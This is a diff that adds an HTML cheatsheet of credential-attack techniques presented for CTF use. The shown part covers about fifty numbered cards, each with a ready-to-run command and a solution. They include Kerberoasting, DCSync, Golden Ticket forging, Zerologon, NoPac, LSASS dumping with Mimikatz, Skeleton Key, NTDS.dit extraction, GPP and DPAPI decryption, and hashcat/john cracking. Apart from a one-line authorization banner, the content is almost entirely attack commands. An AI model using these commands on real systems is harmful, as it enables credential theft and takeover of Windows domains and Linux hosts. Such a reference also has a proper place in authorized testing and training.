@@ -1,0 +1,1256 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Password Cracking Techniques Cheatsheet</title>
+<style>
+  :root {
+    --bg: #0f1117;
+    --surface: #171a23;
+    --surface2: #1f2330;
+    --border: #2a2f3f;
+    --text: #e8e9ed;
+    --text-dim: #9aa0ae;
+    --accent: #7c9eff;
+    --accent2: #5fd3a0;
+    --warn: #e8a84c;
+    color-scheme: dark;
+  }
+  @media (prefers-color-scheme: light) {
+    :root:not([data-theme="dark"]) {
+      --bg: #f5f6fa;
+      --surface: #ffffff;
+      --surface2: #eef0f6;
+      --border: #dde1ea;
+      --text: #1c1e26;
+      --text-dim: #5a5f6e;
+      --accent: #3b5bdb;
+      --accent2: #0f9d6e;
+      --warn: #b4740e;
+      color-scheme: light;
+    }
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    background: var(--bg);
+    color: var(--text);
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    padding-top: env(safe-area-inset-top, 0px);
+    padding-bottom: env(safe-area-inset-bottom, 0px);
+  }
+  header {
+    position: sticky;
+    top: env(safe-area-inset-top, 0px);
+    z-index: 10;
+    background: var(--surface);
+    border-bottom: 1px solid var(--border);
+    padding: 18px 20px 14px;
+  }
+  header h1 {
+    margin: 0 0 4px;
+    font-size: 1.4rem;
+  }
+  header p {
+    margin: 0 0 12px;
+    color: var(--text-dim);
+    font-size: 0.85rem;
+  }
+  .warn-banner {
+    background: rgba(232,168,76,0.12);
+    border: 1px solid var(--warn);
+    color: var(--warn);
+    padding: 8px 12px;
+    border-radius: 8px;
+    font-size: 0.8rem;
+    margin-bottom: 12px;
+  }
+  #search {
+    width: 100%;
+    padding: 10px 14px;
+    border-radius: 10px;
+    border: 1px solid var(--border);
+    background: var(--surface2);
+    color: var(--text);
+    font-size: 0.95rem;
+    margin-bottom: 10px;
+  }
+  .filters {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 6px;
+    overflow-x: auto;
+  }
+  .filter-btn {
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    color: var(--text-dim);
+    padding: 6px 12px;
+    border-radius: 999px;
+    font-size: 0.75rem;
+    cursor: pointer;
+    white-space: nowrap;
+  }
+  .filter-btn.active {
+    background: var(--accent);
+    color: #fff;
+    border-color: var(--accent);
+  }
+  main {
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 16px;
+  }
+  .grid {
+    display: grid;
+    grid-template-columns: 1fr;
+    gap: 12px;
+  }
+  .card {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 14px 16px;
+  }
+  .card-head {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    margin-bottom: 8px;
+    flex-wrap: wrap;
+  }
+  .num {
+    color: var(--accent);
+    font-weight: 700;
+    font-size: 0.8rem;
+  }
+  .card-head h3 {
+    margin: 0;
+    font-size: 1rem;
+    flex: 1;
+    min-width: 150px;
+  }
+  .tag {
+    background: var(--surface2);
+    color: var(--accent2);
+    font-size: 0.68rem;
+    padding: 3px 8px;
+    border-radius: 999px;
+    border: 1px solid var(--border);
+  }
+  .row {
+    margin-top: 6px;
+    display: flex;
+    flex-direction: column;
+    gap: 2px;
+  }
+  .row .label {
+    font-size: 0.68rem;
+    text-transform: uppercase;
+    letter-spacing: 0.04em;
+    color: var(--text-dim);
+  }
+  .row code {
+    display: block;
+    background: var(--surface2);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 6px 10px;
+    font-size: 0.8rem;
+    overflow-x: auto;
+    white-space: pre;
+    color: var(--text);
+  }
+  .row.sol code {
+    border-color: var(--accent2);
+    color: var(--accent2);
+  }
+  .hidden { display: none; }
+  .count-info {
+    color: var(--text-dim);
+    font-size: 0.8rem;
+    margin: 10px 2px;
+  }
+  footer {
+    text-align: center;
+    color: var(--text-dim);
+    font-size: 0.75rem;
+    padding: 24px 16px 40px;
+  }
+</style>
+</head>
+<body>
+<header>
+  <h1>🔐 Password Cracking Techniques — CTF Cheatsheet</h1>
+  <p>102 techniques across AD/Kerberos, Windows, Linux, hash cracking, network, web &amp; cloud</p>
+  <div class="warn-banner">For authorized CTF labs, your own systems, and authorized penetration testing only.</div>
+  <input id="search" type="text" placeholder="Search technique, hash format, tool name...">
+  <div class="filters" id="filters">
+    <button class="filter-btn active" data-cat="all">All (102)</button><button class="filter-btn" data-cat="AD/Kerberos">AD/Kerberos (16)</button><button class="filter-btn" data-cat="Cloud">Cloud (4)</button><button class="filter-btn" data-cat="GPP/SYSVOL">GPP/SYSVOL (3)</button><button class="filter-btn" data-cat="Hash Cracking">Hash Cracking (13)</button><button class="filter-btn" data-cat="Linux Local">Linux Local (14)</button><button class="filter-btn" data-cat="Misc CTF">Misc CTF (7)</button><button class="filter-btn" data-cat="Network Brute">Network Brute (9)</button><button class="filter-btn" data-cat="Reversible Encodings">Reversible Encodings (12)</button><button class="filter-btn" data-cat="Web/App">Web/App (9)</button><button class="filter-btn" data-cat="Windows Local">Windows Local (12)</button><button class="filter-btn" data-cat="Wireless">Wireless (3)</button>
+  </div>
+</header>
+<main>
+  <div class="count-info" id="countInfo">Showing 102 of 102</div>
+  <div class="grid" id="grid">
+    
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#1</span>
+        <h3>AS-REP Roasting</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>$krb5asrep$23$user@DOMAIN:a1b2c3...</code></div>
+      <div class="row"><span class="label">Command</span><code>GetNPUsers.py DOMAIN/ -usersfile users.txt -no-pass -format hashcat</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>hashcat -m 18200 hash.txt rockyou.txt</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#2</span>
+        <h3>Kerberoasting</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>$krb5tgs$23$*user$DOMAIN$spn*$...</code></div>
+      <div class="row"><span class="label">Command</span><code>GetUserSPNs.py DOMAIN/user:pass -request</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>hashcat -m 13100 hash.txt rockyou.txt</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#3</span>
+        <h3>DCSync (krbtgt + all hashes)</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>Administrator:500:aad3b435...:31d6cfe0...</code></div>
+      <div class="row"><span class="label">Command</span><code>secretsdump.py DOMAIN/user:pass@DC-IP -just-dc</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Use NTLM hash directly for PTH, or crack with hashcat -m 1000</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#4</span>
+        <h3>Golden Ticket</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>krbtgt NTLM hash required</code></div>
+      <div class="row"><span class="label">Command</span><code>ticketer.py -nthash &lt;krbtgt_hash&gt; -domain-sid &lt;SID&gt; -domain DOMAIN Administrator</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>export KRB5CCNAME=Administrator.ccache; psexec.py -k -no-pass DOMAIN/Administrator@DC</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#5</span>
+        <h3>Silver Ticket</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>service account NTLM hash</code></div>
+      <div class="row"><span class="label">Command</span><code>ticketer.py -nthash &lt;hash&gt; -domain-sid &lt;SID&gt; -spn cifs/HOST DOMAIN/user</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Forge ticket for specific service without touching DC</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#6</span>
+        <h3>Pass-the-Ticket</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>ticket.ccache file</code></div>
+      <div class="row"><span class="label">Command</span><code>export KRB5CCNAME=ticket.ccache</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>wmiexec.py -k -no-pass DOMAIN/user@target</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#7</span>
+        <h3>Overpass-the-Hash</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>NTLM hash -&gt; TGT</code></div>
+      <div class="row"><span class="label">Command</span><code>getTGT.py -hashes :&lt;NTLM&gt; DOMAIN/user</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Use resulting .ccache with impacket tools via -k</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#8</span>
+        <h3>Unconstrained Delegation Abuse</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>Computer account with TRUSTED_FOR_DELEGATION</code></div>
+      <div class="row"><span class="label">Command</span><code>findDelegation.py DOMAIN/user:pass</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Coerce auth (PrinterBug/PetitPotam) then steal TGT from memory</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#9</span>
+        <h3>Constrained Delegation Abuse</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>msDS-AllowedToDelegateTo set</code></div>
+      <div class="row"><span class="label">Command</span><code>getST.py -spn &lt;spn&gt; -impersonate Administrator DOMAIN/user:pass</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Use resulting ticket for S4U2Proxy access</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#10</span>
+        <h3>Resource-Based Constrained Delegation</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>Write access to msDS-AllowedToActOnBehalfOfOtherIdentity</code></div>
+      <div class="row"><span class="label">Command</span><code>rbcd.py -delegate-to TARGET$ -delegate-from attacker$</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>getST.py then access target service</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#11</span>
+        <h3>Bronze Bit Attack (CVE-2020-17049)</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>S4U2Self/S4U2Proxy forged flags</code></div>
+      <div class="row"><span class="label">Command</span><code>impacket patched getST.py with -force-forwardable</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Bypass forwardable flag restriction</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#12</span>
+        <h3>Skeleton Key (Mimikatz)</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>DC memory patch</code></div>
+      <div class="row"><span class="label">Command</span><code>mimikatz # misc::skeleton</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Login as any user with password &#x27;mimikatz&#x27;</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#13</span>
+        <h3>DCShadow</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>Rogue DC registration</code></div>
+      <div class="row"><span class="label">Command</span><code>mimikatz # lsadump::dcshadow</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Push malicious AD object changes</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#14</span>
+        <h3>Zerologon (CVE-2020-1472)</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>Netlogon null session key</code></div>
+      <div class="row"><span class="label">Command</span><code>zerologon_tester.py DC-NAME DC-IP</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>secretsdump.py after resetting machine account password</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#15</span>
+        <h3>NoPac / sAMAccountName spoofing</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>CVE-2021-42278/42287</code></div>
+      <div class="row"><span class="label">Command</span><code>noPac.py DOMAIN/user:pass -dc-ip IP -shell</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Get SYSTEM shell on DC via impersonation</code></div>
+    </div>
+    <div class="card" data-cat="AD/Kerberos">
+      <div class="card-head">
+        <span class="num">#16</span>
+        <h3>PetitPotam (coerce auth)</h3>
+        <span class="tag">AD/Kerberos</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>MS-EFSR RPC call</code></div>
+      <div class="row"><span class="label">Command</span><code>python3 PetitPotam.py attacker-ip target-ip</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Relay captured auth to ADCS (ESC8) or LDAP</code></div>
+    </div>
+    <div class="card" data-cat="GPP/SYSVOL">
+      <div class="card-head">
+        <span class="num">#17</span>
+        <h3>GPP cpassword decrypt</h3>
+        <span class="tag">GPP/SYSVOL</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>cpassword=&quot;j1Uyj3Vx8TY9LtLZil2uAuZkFQA7VXeDl=&quot;</code></div>
+      <div class="row"><span class="label">Command</span><code>gpp-decrypt j1Uyj3Vx8TY9LtLZil2uAuZkFQA7VXeDl=</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Output: plaintext password (AES fixed key published by MS)</code></div>
+    </div>
+    <div class="card" data-cat="GPP/SYSVOL">
+      <div class="card-head">
+        <span class="num">#18</span>
+        <h3>Metasploit gpp module</h3>
+        <span class="tag">GPP/SYSVOL</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>Groups.xml/Services.xml on SYSVOL share</code></div>
+      <div class="row"><span class="label">Command</span><code>use post/windows/gather/credentials/gpp</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Auto-extract &amp; decrypt all cpassword entries</code></div>
+    </div>
+    <div class="card" data-cat="GPP/SYSVOL">
+      <div class="card-head">
+        <span class="num">#19</span>
+        <h3>CrackMapExec GPP scan</h3>
+        <span class="tag">GPP/SYSVOL</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>SMB share enumeration</code></div>
+      <div class="row"><span class="label">Command</span><code>crackmapexec smb &lt;target&gt; -u user -p pass -M gpp_password</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Lists all GPP stored creds across domain</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#20</span>
+        <h3>SAM+SYSTEM offline dump</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>sam.save / system.save hive files</code></div>
+      <div class="row"><span class="label">Command</span><code>secretsdump.py -sam sam.save -system system.save LOCAL</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>NTLM hashes -&gt; hashcat -m 1000 hash.txt rockyou.txt</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#21</span>
+        <h3>LSASS dump + Mimikatz</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>lsass.dmp</code></div>
+      <div class="row"><span class="label">Command</span><code>mimikatz # sekurlsa::minidump lsass.dmp then sekurlsa::logonpasswords</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Recovers plaintext passwords/NTLM from memory</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#22</span>
+        <h3>NTDS.dit extraction</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>ntds.dit + SYSTEM hive</code></div>
+      <div class="row"><span class="label">Command</span><code>secretsdump.py -ntds ntds.dit -system system.hive LOCAL</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Full domain NTLM hash dump</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#23</span>
+        <h3>DPAPI masterkey decrypt</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>%APPDATA%\Microsoft\Protect\&lt;SID&gt;</code></div>
+      <div class="row"><span class="label">Command</span><code>mimikatz # dpapi::masterkey /in:&lt;file&gt; /sid:&lt;SID&gt; /password:&lt;userpass&gt;</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Recovers masterkey to decrypt DPAPI blobs</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#24</span>
+        <h3>Credential Manager vault dump</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>Windows Vault</code></div>
+      <div class="row"><span class="label">Command</span><code>vaultcmd /listcreds:&quot;Windows Credentials&quot;</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Or mimikatz # vault::cred for cleartext</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#25</span>
+        <h3>LAPS password read</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>ms-Mcs-AdmPwd attribute</code></div>
+      <div class="row"><span class="label">Command</span><code>Get-LAPSPasswords -ComputerName SRV01 (RSAT module)</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Returns plaintext local admin password</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#26</span>
+        <h3>PowerShell history leak</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>ConsoleHost_history.txt</code></div>
+      <div class="row"><span class="label">Command</span><code>type $env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Search for plaintext creds in past commands</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#27</span>
+        <h3>Unattend.xml leftover creds</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>C:\Windows\Panther\Unattend.xml</code></div>
+      <div class="row"><span class="label">Command</span><code>findstr /si password *.xml (on Panther dirs)</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Base64-encoded password: certutil -decode or PowerShell FromBase64String</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#28</span>
+        <h3>Autologon registry creds</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>HKLM\...\Winlogon</code></div>
+      <div class="row"><span class="label">Command</span><code>reg query &quot;HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&quot;</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>DefaultPassword value often in plaintext</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#29</span>
+        <h3>Chrome saved password decrypt</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>Login Data sqlite + DPAPI blob</code></div>
+      <div class="row"><span class="label">Command</span><code>mimikatz # dpapi::chrome /in:&quot;Login Data&quot;</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Or SharpChrome.exe logins</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#30</span>
+        <h3>WiFi saved password recovery</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>netsh wlan profiles</code></div>
+      <div class="row"><span class="label">Command</span><code>netsh wlan show profile name=&quot;SSID&quot; key=clear</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Shows key content in plaintext</code></div>
+    </div>
+    <div class="card" data-cat="Windows Local">
+      <div class="card-head">
+        <span class="num">#31</span>
+        <h3>EFS/BitLocker recovery key extraction</h3>
+        <span class="tag">Windows Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>manage-bde -protectors</code></div>
+      <div class="row"><span class="label">Command</span><code>manage-bde -protectors -get C:</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Recovers 48-digit numeric recovery key</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#32</span>
+        <h3>VNC password (fixed DES key)</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>hex: 6b,cf,2a,4b,6e,5a,ca,0f</code></div>
+      <div class="row"><span class="label">Command</span><code>vncpwd &lt;file&gt;  OR  vncpasswd.py -d -H &lt;hex&gt;</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>DES decrypt w/ fixed key E8 4A D6 60 C4 72 1A E0 -&gt; plaintext</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#33</span>
+        <h3>Cisco Type 7 password</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>password 7 0822455D0A16</code></div>
+      <div class="row"><span class="label">Command</span><code>cisco7decrypt.py 0822455D0A16</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>XOR against known Cisco key array -&gt; plaintext</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#34</span>
+        <h3>Cisco Type 5 (MD5-crypt)</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>$1$mERr$...</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 500 hash.txt rockyou.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Standard md5crypt bruteforce</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#35</span>
+        <h3>PuTTY saved session password</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>HKCU\Software\SimonTatham\Sessions</code></div>
+      <div class="row"><span class="label">Command</span><code>reg query HKCU\Software\SimonTatham\Sessions\&lt;name&gt;</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Often stored in plaintext in &#x27;ProxyPassword&#x27; key</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#36</span>
+        <h3>FileZilla sitemanager.xml</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>base64 &lt;Pass encoding=&quot;base64&quot;&gt;</code></div>
+      <div class="row"><span class="label">Command</span><code>echo &#x27;&lt;b64&gt;&#x27; | base64 -d</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Direct base64 decode, no key needed</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#37</span>
+        <h3>WinSCP saved session</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>Encrypted in registry/ini</code></div>
+      <div class="row"><span class="label">Command</span><code>winscppassword.py -s session_string</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Uses WinSCP&#x27;s known XOR+hash scheme</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#38</span>
+        <h3>pfSense config.xml password</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>MD5/bcrypt hash in XML backup</code></div>
+      <div class="row"><span class="label">Command</span><code>hashcat -m 3200 hash.txt rockyou.txt (bcrypt)</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Crack extracted hash from config.xml</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#39</span>
+        <h3>IIS web.config connection string</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>&lt;connectionStrings&gt; encrypted section</code></div>
+      <div class="row"><span class="label">Command</span><code>aspnet_regiis -pdf &quot;connectionStrings&quot; .</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Decrypts using machine key if accessible</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#40</span>
+        <h3>Keepass KDBX master password</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>database.kdbx</code></div>
+      <div class="row"><span class="label">Command</span><code>keepass2john database.kdbx &gt; hash.txt; john hash.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>AES/Argon2 crack via John/Hashcat -m 13400</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#41</span>
+        <h3>Ansible Vault decrypt</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>$ANSIBLE_VAULT;1.1;AES256</code></div>
+      <div class="row"><span class="label">Command</span><code>ansible-vault decrypt secrets.yml --vault-password-file pass.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Or ansible2john.py + hashcat -m 16900</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#42</span>
+        <h3>Jenkins credentials.xml</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>AES-encrypted in secrets/master.key</code></div>
+      <div class="row"><span class="label">Command</span><code>Use jenkins_credentials_decryptor.py with master.key+hudson.util.Secret</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Decrypts stored Jenkins credentials</code></div>
+    </div>
+    <div class="card" data-cat="Reversible Encodings">
+      <div class="card-head">
+        <span class="num">#43</span>
+        <h3>Docker config.json auth</h3>
+        <span class="tag">Reversible Encodings</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>base64 user:pass</code></div>
+      <div class="row"><span class="label">Command</span><code>echo &#x27;base64str&#x27; | base64 -d</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Direct decode of registry auth</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#44</span>
+        <h3>/etc/shadow crack (sha512crypt)</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>$6$salt$hash...</code></div>
+      <div class="row"><span class="label">Command</span><code>john --format=sha512crypt shadow.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Or hashcat -m 1800 hash.txt rockyou.txt</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#45</span>
+        <h3>unshadow + john</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>passwd + shadow combined</code></div>
+      <div class="row"><span class="label">Command</span><code>unshadow passwd.txt shadow.txt &gt; combined.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>john --wordlist=rockyou.txt combined.txt</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#46</span>
+        <h3>SSH private key passphrase</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>id_rsa encrypted key</code></div>
+      <div class="row"><span class="label">Command</span><code>ssh2john id_rsa &gt; hash.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>john hash.txt  OR  hashcat -m 22921 hash.txt</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#47</span>
+        <h3>LUKS disk encryption crack</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>disk.img LUKS header</code></div>
+      <div class="row"><span class="label">Command</span><code>luks2john disk.img &gt; hash.txt</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>hashcat -m 14600 hash.txt rockyou.txt</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#48</span>
+        <h3>.bash_history leaked creds</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>cat ~/.bash_history</code></div>
+      <div class="row"><span class="label">Command</span><code>grep -i &#x27;pass\|pwd\|ssh\|mysql&#x27; ~/.bash_history</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Manually review for plaintext creds</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#49</span>
+        <h3>MySQL config leaked creds</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>/etc/mysql/debug.cnf, .my.cnf</code></div>
+      <div class="row"><span class="label">Command</span><code>cat ~/.my.cnf</code></div>
+      <div class="row sol"><span class="label">Solution</span><code>Often contains plaintext user/password</code></div>
+    </div>
+    <div class="card" data-cat="Linux Local">
+      <div class="card-head">
+        <span class="num">#50</span>
+        <h3>GPG private key passphrase</h3>
+        <span class="tag">Linux Local</span>
+      </div>
+      <div class="row"><span class="label">Example</span><code>secring.gpg / private-key.asc</code></div>
+      <div class="row"><span class="label">Command</span><code>gpg2john private.key &gt; hash.txt</code></div>
